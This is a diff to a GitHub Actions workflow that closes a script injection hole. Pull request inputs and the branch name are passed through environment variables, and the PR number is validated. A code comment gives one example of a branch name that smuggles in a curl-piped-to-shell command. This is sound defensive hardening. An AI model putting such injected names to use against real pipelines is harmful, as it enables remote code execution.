@@ -32,12 +32,20 @@ jobs:
       - name: Get PR branch info
         id: pr
         uses: actions/github-script@v7
+        # Inputs and the PR's branch name reach scripts through env, never `${{ }}`: an
+        # interpolated value becomes script text (a branch may be named `a;curl${IFS}x|sh`).
+        env:
+          PR_NUMBER: ${{ github.event.inputs.pr_number || inputs.pr_number }}
         with:
           script: |
+            if (!/^[1-9][0-9]*$/.test(process.env.PR_NUMBER)) {
+              core.setFailed(`pr_number must be a positive integer, got '${process.env.PR_NUMBER}'`);
+              return;
+            }
             const pr = await github.rest.pulls.get({
               owner: context.repo.owner,
               repo: context.repo.repo,
-              pull_number: parseInt(context.payload.inputs?.pr_number || '${{ inputs.pr_number }}', 10),
+              pull_number: Number(process.env.PR_NUMBER),
             });
             core.setOutput("head_ref", pr.data.head.ref);
             core.setOutput("head_repo", pr.data.head.repo.full_name);
@@ -48,9 +56,11 @@ jobs:
             }
 
       - name: Checkout PR branch
+        env:
+          HEAD_REF: ${{ steps.pr.outputs.head_ref }}
         run: |
-          git fetch origin "${{ steps.pr.outputs.head_ref }}"
-          git checkout "${{ steps.pr.outputs.head_ref }}"
+          git fetch origin "refs/heads/$HEAD_REF"
+          git checkout -B "$HEAD_REF" FETCH_HEAD
 
       - name: Use Node.js
         uses: actions/setup-node@v6
@@ -65,9 +75,12 @@ jobs:
         run: yarn
 
       - name: Run command
+        env:
+          PR_NUMBER: ${{ github.event.inputs.pr_number || inputs.pr_number }}
+          HEAD_REF: ${{ steps.pr.outputs.head_ref }}
         run: |
           set -euo pipefail
-          echo "Updating PR #${{ github.event.inputs.pr_number || inputs.pr_number }} on branch ${{ steps.pr.outputs.head_ref }}"
+          echo "Updating PR #$PR_NUMBER on branch $HEAD_REF"
           # Recursive checkout already populated submodules at their (branch-identical) pins; a plain
           # `git submodule update` can fail on pins the submodule remote no longer advertises directly
           # (e.g. lib/@matterlabs/zksync-contracts), so keep it non-fatal.
